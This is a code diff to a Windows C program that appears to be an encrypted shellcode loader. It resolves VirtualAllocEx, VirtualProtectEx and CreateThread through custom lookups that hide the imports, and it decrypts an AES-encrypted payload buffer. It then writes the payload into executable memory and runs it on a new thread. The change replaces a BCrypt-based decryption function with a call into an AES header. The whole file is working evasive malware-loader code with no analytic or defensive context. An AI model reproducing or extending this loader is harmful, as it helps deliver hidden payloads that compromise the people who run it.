@@ -4,6 +4,7 @@
 #include <bcrypt.h>
 #include <ntstatus.h>
 #include "bum.h"
+#include "aes.h"
 
 #pragma comment(lib, "bcrypt.lib")
 
@@ -61,64 +62,6 @@ FARPROC CustomGetProcAddress(IN HMODULE hModule, IN LPCSTR LpApiName) {
     return NULL;
 }
 
-BOOL AesDecrypt(PBYTE pbCipher, DWORD cbCipher, PBYTE pbKey, PBYTE pbIV, PBYTE* ppPlain, DWORD* pcbPlain) {
-    BCRYPT_ALG_HANDLE hAlg = NULL;
-    BCRYPT_KEY_HANDLE hKey = NULL;
-    NTSTATUS status = STATUS_SUCCESS;
-    DWORD cbResult = 0, cbKeyObject = 0;
-    PBYTE pbKeyObject = NULL;
-    BOOL ok = FALSE;
-
-    if (cbCipher == 0 || (cbCipher % 16) != 0) {
-        printf("[-] Invalid cbCipher = %lu (mod 16 = %lu)\n", cbCipher, cbCipher % 16);
-        return FALSE;
-    }
-
-    do {
-        status = BCryptOpenAlgorithmProvider(&hAlg, BCRYPT_AES_ALGORITHM, NULL, 0);
-        if (!BCRYPT_SUCCESS(status)) { printf("[-] OpenAlg: 0x%08X\n", status); break; }
-
-        status = BCryptSetProperty(hAlg, BCRYPT_CHAINING_MODE,
-            (PBYTE)BCRYPT_CHAIN_MODE_CBC, sizeof(BCRYPT_CHAIN_MODE_CBC), 0);
-        if (!BCRYPT_SUCCESS(status)) { printf("[-] SetProp CBC: 0x%08X\n", status); break; }
-
-        status = BCryptGetProperty(hAlg, BCRYPT_OBJECT_LENGTH,
-            (PBYTE)&cbKeyObject, sizeof(cbKeyObject), &cbResult, 0);
-        if (!BCRYPT_SUCCESS(status)) { printf("[-] GetProp ObjLen: 0x%08X\n", status); break; }
-
-        pbKeyObject = (PBYTE)HeapAlloc(GetProcessHeap(), 0, cbKeyObject);
-        if (!pbKeyObject) { printf("[-] HeapAlloc keyObject failed\n"); break; }
-
-        status = BCryptGenerateSymmetricKey(hAlg, &hKey,
-            pbKeyObject, cbKeyObject, pbKey, 32, 0);
-        if (!BCRYPT_SUCCESS(status)) { printf("[-] GenSymKey: 0x%08X\n", status); break; }
-
-        status = BCryptDecrypt(hKey, pbCipher, cbCipher, NULL, pbIV, 16,
-                               NULL, 0, &cbResult, BCRYPT_BLOCK_PADDING);
-        if (!BCRYPT_SUCCESS(status)) { printf("[-] Decrypt size query: 0x%08X\n", status); break; }
-
-        PBYTE pbPlain = (PBYTE)HeapAlloc(GetProcessHeap(), 0, cbResult);
-        if (!pbPlain) { printf("[-] HeapAlloc plain failed\n"); break; }
-
-        status = BCryptDecrypt(hKey, pbCipher, cbCipher, NULL, pbIV, 16,
-                               pbPlain, cbResult, &cbResult, BCRYPT_BLOCK_PADDING);
-        if (!BCRYPT_SUCCESS(status)) {
-            printf("[-] Decrypt failed: 0x%08X\n", status);
-            HeapFree(GetProcessHeap(), 0, pbPlain);
-            break;
-        }
-
-        *ppPlain = pbPlain;
-        *pcbPlain = cbResult;
-        ok = TRUE;
-    } while (0);
-
-    if (hKey) BCryptDestroyKey(hKey);
-    if (hAlg) BCryptCloseAlgorithmProvider(hAlg, 0);
-    if (pbKeyObject) HeapFree(GetProcessHeap(), 0, pbKeyObject);
-    return ok;
-}
-
 int main(int argc, char* argv[]) {
     myVirtualAllocEx pVirtualAllocEx = (myVirtualAllocEx)CustomGetProcAddress(CustomGetModuleHandle(L"kernel32.dll"), "VirtualAllocEx");
     myVirtualProtectEx pVirtualProtectEx = (myVirtualProtectEx)CustomGetProcAddress(CustomGetModuleHandle(L"kernel32.dll"), "VirtualProtectEx");
@@ -128,22 +71,13 @@ int main(int argc, char* argv[]) {
     printf("pVirtualProtectEx: 0x%p \n", pVirtualProtectEx);
     printf("pCreateThread: 0x%p \n", pCreateThread);
 
-    // Since buf[] starts with the 16-byte IV followed by the ciphertext:
-    PBYTE pbIV     = (PBYTE)buf;              // first 16 bytes = IV
-    PBYTE pCipher  = (PBYTE)buf + 16;         // remaining = ciphertext
-    DWORD cbCipher = (DWORD)sizeof(buf) - 16;
-
-    printf("[*] sizeof(buf) = %zu, cbCipher = %lu (mod 16 = %lu)\n",
-           sizeof(buf), cbCipher, cbCipher % 16);
-
     PBYTE pPlain = NULL;
     DWORD cbPlain = 0;
 
-    if (!AesDecrypt(pCipher, cbCipher, AesKey, pbIV, &pPlain, &cbPlain)) {
-        printf("[-] AES decrypt failed\n");
-        getchar();
-        return EXIT_FAILURE;
+    if (!SimpleDecryption(buf, sizeof(buf), pKey, pIv, &pPlain, &cbPlain)) {
+        return -1;
     }
+
     printf("[+] Decrypted %lu bytes at 0x%p\n", cbPlain, pPlain);
 
     LPVOID memwrote = pVirtualAllocEx(GetCurrentProcess(), NULL, cbPlain,
@@ -176,6 +110,7 @@ int main(int argc, char* argv[]) {
         getchar();
         return EXIT_FAILURE;
     }
+    getchar();
     printf("[+] Thread started: 0x%p\n", hThread);
 
     WaitForSingleObject(hThread, INFINITE);
